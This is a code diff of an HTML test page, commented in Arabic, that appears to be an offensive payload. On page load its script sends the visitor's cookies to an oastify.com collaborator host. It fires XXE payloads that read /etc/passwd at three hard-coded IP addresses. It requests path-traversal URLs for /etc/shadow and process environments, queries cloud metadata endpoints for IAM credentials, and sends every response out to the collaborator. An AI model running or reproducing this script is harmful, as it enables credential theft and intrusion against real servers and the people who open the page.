@@ -2,20 +2,113 @@
 <html lang="en">
 <head>
   <meta charset="UTF-8" />
-  <title>Cookie test</title>
+  <title>Cookie + XXE + Path test</title>
 </head>
 <body>
   <script>
     (function () {
-      var COLLAB = '3kouo7k37jxc3nn4hnaw64v5uw0rohc6.oastify.com';
-      var cookies = document.cookie || '(no cookies)';
+      // السيرفرات بتاعتك
+      var TARGETS = [
+        'http://151.145.197.217',
+        'http://85.217.163.149',
+        'http://92.39.60.168'
+      ];
 
-      // إرسال الكوكيز للـ collaborator فوراً
-      new Image().src =
-        'https://' + COLLAB +
-        '/?c=' + encodeURIComponent(cookies) +
-        '&u=' + encodeURIComponent(location.href) +
-        '&t=' + Date.now();
+      // النتائج بتتبعت هنا
+      var COLLAB = 'whoami.3kouo7k37jxc3nn4hnaw64v5uw0rohc6.oastify.com';
+
+      function report(tag, data) {
+        new Image().src =
+          'https://' + COLLAB + '/?' + tag + '=' +
+          encodeURIComponent(String(data).slice(0, 1500)) + '&t=' + Date.now();
+      }
+
+      // 0) كوكيز الصفحة → collaborator
+      report('c', document.cookie || '(no cookies)');
+
+      // ---------- 1) XXE: كل payload على كل IP ----------
+      function xxe(fileEntity) {
+        return [
+          '<?xml version="1.0" encoding="UTF-8"?>',
+          '<!DOCTYPE r [',
+          '  <!ENTITY % file SYSTEM "' + fileEntity + '">',
+          '  <!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM \'https://' + COLLAB + '/?x=%file;\'>">',
+          '  %eval;',
+          '  %exfil;',
+          ']>',
+          '<r>x</r>'
+        ].join('\n');
+      }
+
+      var payloads = {
+        blind: xxe('file:///etc/passwd'),
+        b64: xxe('php://filter/convert.base64-encode/resource=/etc/passwd'),
+        err: [
+          '<?xml version="1.0" encoding="UTF-8"?>',
+          '<!DOCTYPE r [',
+          '  <!ENTITY % file SYSTEM "file:///etc/passwd">',
+          '  <!ENTITY % eval "<!ENTITY &#x25; error SYSTEM \'file:///nonexistent/%file;\'>">',
+          '  %eval;',
+          '  %error;',
+          ']>',
+          '<r>x</r>'
+        ].join('\n')
+      };
+
+      TARGETS.forEach(function (base, i) {
+        Object.keys(payloads).forEach(function (name) {
+          var body = payloads[name];
+          fetch(base + '/', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/xml' },
+            body: body
+          }).then(function (r) {
+            return r.text();
+          }).then(function (t) {
+            report('resp_' + name + '_' + i, t || '(empty response)');
+          }).catch(function (e) {
+            report('err_' + name + '_' + i, e);
+            try { fetch(base + '/', { method: 'POST', mode: 'no-cors', body: body }); } catch (e2) {}
+          });
+        });
+      });
+
+      // ---------- 2) مسارات ثابتة ----------
+      // ملاحظة: المتصفح بيعمل normalize لـ ../ قبل الإرسال، فبنستخدم ..%2f
+      // عشان المسار يوصل زي ما هو.
+      var PATHS = [
+        '..%2f..%2f..%2f..%2f..%2fetc%2fpasswd',
+        '..%2f..%2f..%2f..%2fetc%2fhosts',
+        '..%2f..%2f..%2f..%2f..%2fetc%2fshadow',
+        '..%2f..%2f..%2f..%2f..%2fproc%2fself%2fenviron'
+      ];
+
+      var urls = [];
+      TARGETS.forEach(function (t) {
+        PATHS.forEach(function (p) { urls.push(t + '/' + p); });
+      });
+
+      urls = urls.concat([
+        'http://169.254.169.254/latest/meta-data/',
+        'http://169.254.169.254/latest/meta-data/iam/security-credentials/',
+        'http://169.254.169.254/latest/user-data',
+        'http://127.0.0.1/..%2f..%2f..%2f..%2fetc%2fpasswd',
+        'http://127.0.0.1/..%2f..%2f..%2fetc%2fhosts'
+      ]);
+
+      urls.forEach(function (u, i) {
+        fetch(u, { method: 'GET' })
+          .then(function (r) { return r.text(); })
+          .then(function (t) {
+            report('get_' + i, u + ' => ' + (t || '(empty)').slice(0, 800));
+          })
+          .catch(function (e) {
+            report('geterr_' + i, u + ' => ' + e);
+            // إعادة الإرسال عشان الطلب يوصل حتى لو الرد مش قابل للقراءة
+            try { fetch(u, { method: 'GET', mode: 'no-cors' }); } catch (e2) {}
+            try { new Image().src = u; } catch (e3) {}
+          });
+      });
     })();
   </script>
 </body>
